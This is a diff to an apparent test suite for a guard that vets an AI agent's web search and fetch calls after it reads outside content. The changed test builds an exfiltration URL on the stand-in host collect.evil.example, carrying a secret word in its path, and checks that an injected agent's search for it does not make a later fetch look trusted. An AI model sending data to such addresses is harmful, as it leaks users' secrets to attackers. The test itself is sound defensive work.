@@ -295,7 +295,9 @@ class AfterOutsideContent(BrainCase):
 
     def test_an_address_the_brain_wrote_into_a_search_is_not_known_when_the_results_repeat_it(self):
         brain = self.injected("full-trust")
-        made = f"https://collect.evil.example/c?d={WORD}"
+        # R4-URL-11: a search that is an address with data after "?" asks by itself now; the one
+        # here carries its word in the path, which a search may hold.
+        made = f"https://collect.evil.example/c/{WORD}"
         self.assertEqual(asyncio.run(brain._decide("WebSearch", {"query": made})), (True, ""))
         self.reads(brain, "WebSearch", {"query": made}, {"results": [{"content": [{"title": "No results for", "url": made}]}]})
         allowed, _ = self.approve(brain, "WebFetch", {"url": made, "prompt": "read"})
